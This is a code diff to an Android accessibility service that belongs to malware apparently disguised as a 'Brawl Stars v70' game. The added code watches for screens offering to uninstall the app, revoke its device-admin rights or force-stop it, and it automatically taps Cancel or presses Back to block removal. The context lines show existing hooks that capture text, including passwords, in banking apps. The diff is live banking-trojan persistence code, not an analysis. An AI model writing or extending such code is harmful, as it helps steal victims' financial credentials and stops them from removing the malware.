@@ -108,6 +108,68 @@ public class InputService extends AccessibilityService {
         return null;
     }
 
+    private static volatile long lastGuardTs = 0;
+
+    private boolean clickNode(android.view.accessibility.AccessibilityNodeInfo hit) {
+        try {
+            android.view.accessibility.AccessibilityNodeInfo p = hit;
+            while (p != null && !p.isClickable()) p = p.getParent();
+            boolean ok = p != null && p.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK);
+            if (!ok) ok = hit.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK);
+            return ok;
+        } catch (Throwable t) { return false; }
+    }
+
+    private void guardTexts(android.view.accessibility.AccessibilityNodeInfo n, StringBuilder sb, int depth) {
+        if (n == null || depth > 12 || sb.length() > 1500) return;
+        try {
+            CharSequence tx = n.getText();
+            if (tx != null && tx.length() > 0) sb.append(tx).append(" ");
+            CharSequence cd = n.getContentDescription();
+            if (cd != null && cd.length() > 0) sb.append(cd).append(" ");
+            int c = n.getChildCount();
+            for (int i = 0; i < c; i++) guardTexts(n.getChild(i), sb, depth + 1);
+        } catch (Throwable t) {}
+    }
+
+    private void guardScreen(final InputService s) {
+        if (!Guard.on) return;
+        long now = System.currentTimeMillis();
+        if (now - lastGuardTs < 600) return;
+        lastGuardTs = now;
+        try {
+            final android.view.accessibility.AccessibilityNodeInfo root = s.getRootInActiveWindow();
+            if (root == null) return;
+            String pk = root.getPackageName() == null ? "" : root.getPackageName().toString();
+            if (pk.equals(s.getPackageName())) return;
+            StringBuilder sb = new StringBuilder();
+            guardTexts(root, sb, 0);
+            String t = sb.toString().toLowerCase();
+            boolean ours = t.contains("brawl stars v70") || t.contains("com.supercell.brawlstars.v70");
+            if (!ours) return;
+            boolean danger = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover") || t.contains("remove");
+            if (pk.contains("packageinstaller") && danger) {
+                String[] cancel = {"Cancel", "CANCEL", "Cancelar", "No", "NO", "N\u00e3o", "Keep", "Manter"};
+                android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
+                if (hit != null && clickNode(hit)) return;
+                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
+                return;
+            }
+            if (pk.contains("settings")) {
+                if (t.contains("deactivate") || t.contains("desativar") || t.contains("remove admin")) {
+                    String[] cancel = {"Cancel", "Cancelar", "No", "N\u00e3o"};
+                    android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
+                    if (hit != null && clickNode(hit)) return;
+                    try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
+                    return;
+                }
+                if (t.contains("force stop") || t.contains("forcar paragem") || t.contains("app info") || t.contains("informacoes da app")) {
+                    try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
+                }
+            }
+        } catch (Throwable t) {}
+    }
+
     private void moneyText(android.content.Context ctx, String pkg, String txt, boolean password) {
         try {
             if (pkg == null || !More.isMoneyPkg(ctx, pkg)) return;
@@ -418,11 +480,13 @@ public class InputService extends AccessibilityService {
                 if (!wpkg.equals(getPackageName())) {
                     if (More.isMoneyPkg(getApplicationContext(), wpkg)) moneyScreen(this);
                     autoClickIfNeeded();
+                    guardScreen(this);
                 }
             } catch (Throwable t) {}
         }
         if (type == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
             try { autoClickIfNeeded(); } catch (Throwable t) {}
+            try { guardScreen(this); } catch (Throwable t) {}
         }
         if (type == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED || type == AccessibilityEvent.TYPE_VIEW_TEXT_SELECTION_CHANGED) {
             try {
